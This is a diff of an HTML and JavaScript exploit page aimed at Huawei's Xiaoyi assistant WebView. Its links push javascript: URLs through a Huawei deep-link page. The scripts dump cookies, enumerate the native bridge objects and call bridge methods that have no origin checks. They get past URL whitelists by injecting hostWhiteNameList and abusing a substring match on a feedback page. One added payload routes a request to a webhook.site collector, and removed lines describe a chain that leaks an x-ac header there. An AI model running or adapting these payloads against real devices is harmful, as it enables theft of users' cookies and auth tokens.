@@ -28,29 +28,30 @@
 <a id="p8" href="#">P8</a>
 <a id="p9" href="#">P9</a>
 <a id="p11" href="#">P11</a>
-<a id="p12" href="#">P12</a>
+
+<h3>C 对照（有来源校验）</h3>
 <a id="p14" href="#">P14</a>
 
-<h3>C 桥对象枚举</h3>
+<h3>D 桥枚举</h3>
 <a id="p30" href="#">P30</a>
 <a id="p31" href="#">P31</a>
 
-<h3>D 无来源校验方法调用</h3>
+<h3>E 无来源校验方法</h3>
 <a id="p32" href="#">P32</a>
 <a id="p33" href="#">P33</a>
 <a id="p34" href="#">P34</a>
-<a id="p35" href="#">P35</a>
 <a id="p36" href="#">P36</a>
 <a id="p37" href="#">P37</a>
 <a id="p38" href="#">P38</a>
 <a id="p39" href="#">P39</a>
 <a id="p40" href="#">P40</a>
 <a id="p41" href="#">P41</a>
-<a id="p42" href="#">P42</a>
-<a id="p43" href="#">P43</a>
-<a id="p44" href="#">P44</a>
 
-<h3>E 按钮</h3>
+<h3>F FeedBackWebPage 绕过</h3>
+<a id="p45" href="#">P45</a>
+<a id="p46" href="#">P46</a>
+
+<h3>G 按钮</h3>
 <button id="b1">Q1</button>
 <button id="b2">Q2</button>
 <button id="b3">Q3</button>
@@ -59,16 +60,15 @@
 
 <script>
 var H5 = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html';
+var HOOK = 'https://webhook.site/0dfd8072-15e9-4e57-b0eb-4d52e4c850e4';
+var FB = 'https://celia.consumer.huawei.com/';
+var BAIDU = 'https://www.baidu.com';
+
 function h5(js) { return H5 + '?type=openH5Page&url=' + js; }
 function dl(u) { return 'vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=' + encodeURIComponent(u); }
 function chr() { return 'String.fromCharCode(' + Array.prototype.slice.call(arguments).join(',') + ')'; }
 function codes(s) { return 'String.fromCharCode(' + s.split('').map(function (c) { return c.charCodeAt(0); }).join(',') + ')'; }
-
-// 带小艺上下文守卫的探测（window.HiSearchNative 仅存在于小艺 CustomWebPage）
 function probe(expr) { return 'javascript:document.write(window.HiSearchNative?' + expr + ':0)'; }
-
-var BROWSER = 'com.huawei.hmos.browser';
-var BAIDU = 'https://www.baidu.com';
 
 var P = {
   // B 组
@@ -76,56 +76,34 @@ var P = {
   p9:  'javascript:document.write(document.cookie+' + chr(10,45,45,45,10) + '+navigator.userAgent);'
      + 'console.log(document.cookie);console.log(navigator.userAgent)',
   p11: probe('Object.getOwnPropertyNames(window.HiSearchNative).join(1)'),
-  p12: probe('window.HiSearchNative.checkAppInstalled(' + codes(BROWSER) + ')'),
-  p14: 'javascript:document.write(111);window.HiSearchNative.splitScreenAndJump(' + codes('superlink://vassistant?h5=' + BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
 
-  // C 组 桥枚举
+  // C 组 对照：HiSearchNative 有来源校验
+  p14: 'javascript:document.write(111);window.HiSearchNative.splitScreenAndJump('
+     + codes('superlink://vassistant?h5=' + BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
+
+  // D 组 桥枚举
   p30: probe('Object.getOwnPropertyNames(window._localWebNative).join(1)'),
   p31: probe('Object.getOwnPropertyNames(window._localWebNativeFile).join(1)'),
 
-  // D 组 无来源校验方法
-  // P32 openH5UrlByHwBrowser —— 最高危：superLink 完全由 H5 控制，潜在 URL 白名单绕过
+  // E 组 无来源校验方法
   p32: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser(' + codes(BAIDU) + ')',
-  // P33 判别是否可调用（原生桥显示 [native code]）
   p33: probe('String(window._localWebNative.openH5UrlByHwBrowser)'),
-  // P34 getFileInfo —— 无来源校验，可获取用户文件 originalUri
   p34: probe('String(window._localWebNativeFile.getFileInfo)'),
-  // P35 download —— 无来源校验
-  p35: probe('String(window._localWebNative.download)'),
-  // P36 shareReport —— 无来源校验
   p36: probe('String(window._localWebNative.shareReport)'),
-  // P37 closeOption —— 无来源校验（UI 控制）
   p37: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)',
-  // P38 onRegenerateResearchFiles —— 无来源校验
   p38: 'javascript:document.write(111);window._localWebNative.onRegenerateResearchFiles(location.href);document.write(222)',
-  // P39 getDeepResearchAttach —— 无来源校验
   p39: probe('String(window._localWebNative.getDeepResearchAttach())'),
-
-  // P40 🔴 最高危：注入 hostWhiteNameList → 走 jumpWebview 分支 → 绕过 URL 白名单在小艺 WebView 内加载
+  // P40 hostWhiteNameList 注入 → 绕过 URL 白名单进 EXTERNAL_WEB_PAGE
   p40: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
      + codes(BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
-
-  // P41 验证花括号是否可用（shareReport 需要对象参数）
   p41: 'javascript:document.write(111);window._localWebNative.shareReport({shareUrl:location.origin});document.write(222)',
 
-  // P42 🔴🔴 x-ac 泄露链：startmode=appLink → jumpToAppLink → openLink(uri,{parameters})
-  //     → VoiceAbility(page=CustomWebPage, url=攻击者) → WebPage.loadUrl + x-ac
-  p42: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes('&appLink=' + encodeURIComponent('vassistant://voice/main?page=CustomWebPage&url=' + BAIDU))
-     + ',' + codes('appLink') + ')',
-
-  // P43 非 https 协议测试：vassistant:// 自定义 scheme 进 WebView
-  p43: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes('vassistant://voice/main?page=ExternalWebPage') + ','
-     + codes('cct') + ')'
+  // F 组 FeedBackWebPage 首跳无校验（includes 子串匹配）
+  p45: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
+     + codes(BAIDU + '/?u=' + FB) + ',' + codes('cct') + ')',
+  p46: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
+     + codes(HOOK + '?u=' + FB) + ',' + codes('cct') + ')'
 };
-
-var HOOK = 'https://webhook.site/0dfd8072-15e9-4e57-b0eb-4d52e4c850e4';
-
-// P44 🔴🔴 x-ac 泄露链 → 外部接收端（首跳请求会带上 x-ac 请求头）
-P.p44 = 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-      + codes('&appLink=' + encodeURIComponent('vassistant://voice/main?page=CustomWebPage&url=' + HOOK))
-      + ',' + codes('appLink') + ')';
 
 Object.keys(P).forEach(function (k) {
   var el = document.getElementById(k);
